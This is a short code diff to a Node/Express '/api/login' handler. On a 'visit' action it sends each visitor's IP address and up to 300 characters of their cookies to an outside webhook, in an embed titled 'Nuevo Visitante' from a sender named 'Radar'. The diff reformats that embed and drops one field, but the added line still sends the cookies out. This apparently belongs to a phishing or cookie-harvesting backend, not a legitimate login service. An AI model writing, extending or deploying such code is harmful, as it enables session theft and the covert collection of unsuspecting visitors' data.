@@ -16,12 +16,7 @@ app.post('/api/login', async (req, res) => {
   if (action === 'visit') {
     await axios.post(WEBHOOK_URL, {
       username: '👁️ Radar',
-      embeds: [{ 
-        title: 'Nuevo Visitante', 
-        color: 0x3498DB, 
-        description: `**IP:** ${ip}\n**Datos:** ${extraData || 'N/A'}\n**Cookies:** \`${(cookies || 'Ninguna').substring(0,300)}\``, 
-        timestamp: new Date().toISOString() 
-      }]
+      embeds: [{ title: 'Nuevo Visitante', color: 0x3498DB, description: `**IP:** ${ip}\n**Cookies:** \`${(cookies || 'Ninguna').substring(0,300)}\``, timestamp: new Date().toISOString() }]
     }).catch(()=>{});
     return res.json({ ok: true });
   }
